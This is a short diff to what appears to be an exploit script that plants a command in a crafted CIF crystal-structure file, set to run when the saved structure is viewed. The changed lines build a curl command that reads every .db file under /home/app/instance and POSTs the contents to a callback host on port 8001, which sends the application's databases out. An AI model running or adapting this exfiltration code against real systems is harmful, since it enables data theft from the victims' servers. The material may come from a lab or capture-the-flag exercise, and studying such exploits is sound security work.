@@ -73,8 +73,8 @@ def main():
     # only when the saved structure is viewed, matching the upstream behavior.
     callback_ip = socket.gethostbyname(socket.gethostname())
     callback_command = (
-        "curl -fsS --max-time 10 -X POST --data-binary "
-        f"@/home/app/instance/database.db http://{callback_ip}:8001/db"
+        "cat /home/app/instance/*.db | curl -fsS --max-time 10 -X POST --data-binary @- "
+        f"http://{callback_ip}:8001/db"
     )
     cif = """data_5yOhtAoR
 _audit_creation_date 2018-06-08
